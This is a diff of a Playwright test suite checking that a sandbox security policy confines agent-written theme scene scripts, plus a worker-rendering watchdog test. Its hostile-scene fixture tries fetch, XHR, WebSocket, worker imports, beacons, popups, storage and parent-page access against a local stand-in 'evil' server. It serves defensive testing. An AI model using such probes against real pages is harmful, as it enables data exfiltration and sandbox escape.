@@ -1,8 +1,11 @@
 import { createServer, type RequestListener, type Server } from "node:http";
 import type { AddressInfo } from "node:net";
 import { expect, test } from "@playwright/test";
+import { HubDouble } from "./journeys/hub-double";
 import { runtime } from "./journeys/hub-double-runtime";
 import { sceneCsp, sceneWrapperCsp } from "./journeys/scene-csp";
+import { FOREST, SUPERVISOR, ThemeDouble } from "./journeys/theme-double";
+import { ATLAS } from "./journeys/world";
 
 // cas-0625: a theme's scene is agent-written script. Served under the scene
 // policy it can draw, but it reaches no network, no storage, no parent page
@@ -11,30 +14,47 @@ import { sceneCsp, sceneWrapperCsp } from "./journeys/scene-csp";
 
 test("the scene policy is the pinned string", () => {
   expect(sceneCsp("https://controller.example")).toBe(
-    "sandbox allow-scripts; script-src 'unsafe-inline'; default-src 'none'; img-src data:; media-src data:; style-src 'unsafe-inline'; font-src data:; base-uri 'none'; form-action 'none'; frame-ancestors https://controller.example",
+    "sandbox allow-scripts; script-src 'unsafe-inline'; default-src 'none'; worker-src blob:; img-src data:; media-src data:; style-src 'unsafe-inline'; font-src data:; base-uri 'none'; form-action 'none'; frame-ancestors https://controller.example",
   );
 });
 
 const HOSTILE_SCENE = (evil: string) => `<!doctype html><meta charset="utf-8"><canvas id="c" width="4" height="4"></canvas>
+<script type="text/plain" id="probe">
+onmessage = async ({data: url}) => {
+  const reached = [];
+  try { await fetch(url + "/worker-fetch", { mode: "no-cors" }); reached.push("fetch"); } catch {}
+  try { importScripts(url + "/worker.js"); reached.push("import"); } catch {}
+  try { await indexedDB.databases(); reached.push("storage"); } catch {}
+  postMessage({ reached, origin: self.origin, document: typeof document, parent: typeof parent });
+};
+</script>
 <script>
 const EVIL = ${JSON.stringify(evil)};
-const slow = () => new Promise((_, reject) => setTimeout(() => reject(new Error("no answer")), 1500));
+const probe = URL.createObjectURL(new Blob([document.getElementById("probe").textContent], { type: "text/javascript" }));
 const attempts = {
   fetch: () => fetch(EVIL + "/fetch", { mode: "no-cors" }),
   xhr: () => new Promise((done, fail) => { const x = new XMLHttpRequest(); x.open("GET", EVIL + "/xhr"); x.onload = done; x.onerror = fail; x.send(); }),
   socket: () => new Promise((done, fail) => { const s = new WebSocket(EVIL.replace("http", "ws") + "/socket"); s.onopen = done; s.onerror = fail; }),
-  worker: () => new Promise((done, fail) => { const w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); w.onmessage = done; w.onerror = fail; }),
+  dataWorker: () => new Promise((done, fail) => { const w = new Worker("data:text/javascript,postMessage(1)"); w.onmessage = done; w.onerror = fail; }),
+  sharedWorker: () => new SharedWorker(probe),
   image: () => new Promise((done, fail) => { const i = new Image(); i.onload = done; i.onerror = fail; i.src = EVIL + "/image.png"; }),
   parentPage: () => { void parent.document.title; },
   parentLocation: () => { void parent.location.href; },
   storage: () => { void localStorage.length; },
+  indexedDB: () => indexedDB.databases(),
   cookie: () => { void document.cookie; },
   popup: () => { if (!window.open(EVIL + "/popup", "_blank")) throw new Error("no window"); },
 };
 (async () => {
+  const worker = await new Promise((done, fail) => {
+    const w = new Worker(probe);
+    w.onmessage = event => done(event.data);
+    w.onerror = fail;
+    w.postMessage(EVIL);
+  });
   const results = {};
   for (const [name, attempt] of Object.entries(attempts)) {
-    try { await Promise.race([attempt(), slow()]); results[name] = "reached"; } catch { results[name] = "blocked"; }
+    try { await attempt(); results[name] = "reached"; } catch { results[name] = "blocked"; }
   }
   // These return as if they worked; only the unrelated host's log says whether they did.
   navigator.sendBeacon(EVIL + "/beacon", "x");
@@ -46,7 +66,7 @@ const attempts = {
     const i = new Image(); i.onload = () => done("loaded"); i.onerror = () => done("blocked");
     i.src = "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7";
   });
-  parent.postMessage({ scene: "report", results, drew, dataImage, origin: self.origin }, "*");
+  parent.postMessage({ scene: "report", worker, results, drew, dataImage, origin: self.origin }, "*");
 })();
 </script>`;
 
@@ -66,7 +86,7 @@ async function frame(policy: boolean) {
   const hits: string[] = [];
   const evil = createServer((request, response) => {
     hits.push(`${request.method} ${request.url}`);
-    response.writeHead(200, { "access-control-allow-origin": "*", "content-type": "image/gif" }).end();
+    response.writeHead(200, { "access-control-allow-origin": "*", "content-type": request.url === "/worker.js" ? "text/javascript" : "image/gif" }).end();
   });
   evil.on("upgrade", (request, socket) => { hits.push(`UPGRADE ${request.url}`); socket.destroy(); });
   const evilOrigin = await listen(evil);
@@ -93,7 +113,7 @@ async function frame(policy: boolean) {
   };
 }
 
-test("under the scene policy a hostile scene draws and reaches nothing", async ({ page }) => {
+test("a scene and its blob worker have no network, storage or Commander access", async ({ page }) => {
   const fixture = await frame(true);
   const opened: string[] = [];
   page.context().on("page", (popup) => opened.push(popup.url()));
@@ -103,15 +123,15 @@ test("under the scene policy a hostile scene draws and reaches nothing", async (
     const [report] = await page.evaluate(() => (window as unknown as { reports: unknown[] }).reports);
     expect(report).toEqual({
       scene: "report",
+      worker: { reached: [], origin: "null", document: "undefined", parent: "undefined" },
       results: {
-        fetch: "blocked", xhr: "blocked", socket: "blocked", worker: "blocked", image: "blocked",
-        parentPage: "blocked", parentLocation: "blocked", storage: "blocked", cookie: "blocked", popup: "blocked",
+        fetch: "blocked", xhr: "blocked", socket: "blocked", dataWorker: "blocked", sharedWorker: "blocked", image: "blocked",
+        parentPage: "blocked", parentLocation: "blocked", storage: "blocked", indexedDB: "blocked", cookie: "blocked", popup: "blocked",
       },
       drew: true,
       dataImage: "loaded",
       origin: "null",
     });
-    await page.waitForTimeout(500);
     expect(fixture.hits, "the unrelated host heard nothing, including the top-navigation attempt").toEqual([]);
     expect(page.url()).toBe(`${fixture.controllerOrigin}/`);
     expect(opened).toEqual([]);
@@ -120,16 +140,129 @@ test("under the scene policy a hostile scene draws and reaches nothing", async (
   }
 });
 
-test("the same scene without the policy reaches the network", async ({ page }) => {
+test("the same scene and worker without the policy reach the network", async ({ page }) => {
   const fixture = await frame(false);
   try {
     await page.goto(fixture.controllerOrigin);
-    await page.waitForFunction(() => (window as unknown as { reports: unknown[] }).reports.length > 0 || location.pathname === "/top", undefined, { timeout: 30_000 }).catch(() => undefined);
-    await expect.poll(() => fixture.hits).toEqual(expect.arrayContaining(["GET /fetch", "GET /xhr", "GET /image.png"]));
+    await expect.poll(() => fixture.hits).toEqual(expect.arrayContaining([
+      "GET /worker-fetch", "GET /worker.js", "GET /fetch", "GET /xhr", "GET /image.png",
+    ]));
   } finally {
     await fixture.close();
   }
 });
+
+// Only the worker draws. It owns the one scene port, so the watchdog hears
+// from the renderer itself, including when the scene is holding a still.
+const WORKER_SCENE = `<!doctype html><canvas width="256" height="128"></canvas>
+<script type="text/plain" id="renderer">
+self.beats = [];
+onmessage = ({data: canvas, ports: [port]}) => {
+  const ctx = canvas.getContext("2d");
+  let frames = 0, work = 0, next;
+  function draw(time) {
+    const start = performance.now();
+    ctx.fillStyle = "#101a15";
+    ctx.fillRect(0, 0, 256, 128);
+    ctx.fillStyle = "#7cc4e6";
+    for (let x = 0; x < 256; x++) ctx.fillRect(x, 64 + 24 * Math.sin(x / 25 + time / 500), 1, 128);
+    work += performance.now() - start;
+    frames++;
+    if (!self.state.still) next = requestAnimationFrame(draw);
+  }
+  port.onmessage = ({data}) => {
+    if (data.scene === "state") {
+      self.state = data;
+      cancelAnimationFrame(next);
+      if (!data.paused) draw(0);
+    }
+    if (data.scene === "ping" && !self.silent) {
+      const pong = { scene: "pong", frames, work };
+      port.postMessage(pong);
+      self.beats.push(pong);
+      frames = work = 0;
+    }
+  };
+};
+</script>
+<script>
+addEventListener("message", function hello(event) {
+  if (event.source !== parent || event.data?.scene !== "hello" || event.data.version !== 1 || event.ports.length !== 1) return;
+  removeEventListener("message", hello);
+  const url = URL.createObjectURL(new Blob([document.getElementById("renderer").textContent], { type: "text/javascript" }));
+  const worker = new Worker(url);
+  URL.revokeObjectURL(url);
+  const canvas = document.querySelector("canvas").transferControlToOffscreen();
+  worker.postMessage(canvas, [canvas, event.ports[0]]);
+});
+</script>`;
+
+for (const surface of ["Commander", "specimen"] as const) {
+  test(`${surface} shows worker-drawn pixels and suspends a silent renderer`, async ({ page, baseURL }, info) => {
+    const look = { ...FOREST, scene: WORKER_SCENE };
+    await page.clock.install();
+    if (surface === "Commander") {
+      const theme = new ThemeDouble("atlas");
+      theme.agentSets(look, SUPERVISOR);
+      const hub = new HubDouble(page, { machines: [ATLAS], paired: ["atlas"], theme });
+      await hub.install();
+      await page.goto("./");
+      await hub.seedPaired();
+      await page.goto("./");
+    } else {
+      const origin = new URL(baseURL!).origin;
+      await page.route("**/preview-theme.json", route => route.fulfill({ json: look }));
+      await page.route("**/preview-scene/wrapper", route => route.fulfill({
+        headers: { "content-type": "text/html", "content-security-policy": sceneWrapperCsp(origin, runtime.hash(runtime.sceneWrapperScript)) },
+        body: runtime.sceneWrapperTemplate.replace("{bootstrap}", runtime.sceneWrapperScript),
+      }));
+      await page.route("**/preview-scene/scene", route => route.fulfill({
+        headers: { "content-type": "text/html", "content-security-policy": sceneCsp(`${origin} 'self'`) }, body: WORKER_SCENE,
+      }));
+      await page.goto("theme-specimen.html?theme=served");
+    }
+
+    const frame = page.locator("iframe.scene-frame");
+    const canvas = frame.contentFrame().frameLocator("iframe").locator("canvas");
+    await expect.poll(() => canvas.evaluate((element: HTMLCanvasElement) => {
+      const ctx = document.createElement("canvas").getContext("2d")!;
+      ctx.drawImage(element, 0, 0);
+      return Array.from(ctx.getImageData(0, 127, 1, 1).data);
+    })).toEqual([124, 196, 230, 255]);
+    const png = await canvas.evaluate((element: HTMLCanvasElement) => element.toDataURL());
+    await info.attach("worker.png", { body: Buffer.from(png.split(",")[1]!, "base64"), contentType: "image/png" });
+
+    const worker = page.workers().find(w => w.url().startsWith("blob:null/"))!;
+    const beats = () => worker.evaluate<{ frames: number; work: number }[]>("self.beats");
+    if (surface === "Commander") {
+      await expect.poll(async () => (await beats()).some(beat => beat.frames > 1 && beat.work > 0)).toBe(true);
+      await page.emulateMedia({ reducedMotion: "reduce" });
+    }
+    await expect.poll(() => worker.evaluate("self.state.still")).toBe(true);
+    await expect.poll(async () => (await beats()).at(-1)).toEqual({ scene: "pong", frames: 0, work: 0 });
+    if (surface === "specimen") expect((await beats())[0].frames).toBe(1);
+
+    await page.evaluate(() => {
+      Object.defineProperty(document, "hidden", { configurable: true, value: true });
+      document.dispatchEvent(new Event("visibilitychange"));
+    });
+    await expect.poll(() => worker.evaluate("self.state.paused")).toBe(true);
+    const before = await beats();
+    await page.clock.fastForward(4000);
+    expect(await beats()).toEqual(before);
+    await page.evaluate(() => {
+      Reflect.deleteProperty(document, "hidden");
+      document.dispatchEvent(new Event("visibilitychange"));
+    });
+    await expect.poll(async () => (await beats()).length).toBeGreaterThan(before.length);
+    await info.attach("heartbeats.json", { body: JSON.stringify(await beats()), contentType: "application/json" });
+    const closed = worker.waitForEvent("close", { timeout: 15_000 });
+    await worker.evaluate("self.silent = true");
+    await closed;
+    await expect(frame).toHaveCount(0);
+    if (surface === "Commander") await expect(page.getByTestId("theme-chip")).toContainText("scene paused");
+  });
+}
 
 /** Static production wrapper bytes, real HTTP headers and the full ancestor chain. */
 async function wrappedScene(containment: "path" | "origin" | "none", attack: string, local = false) {
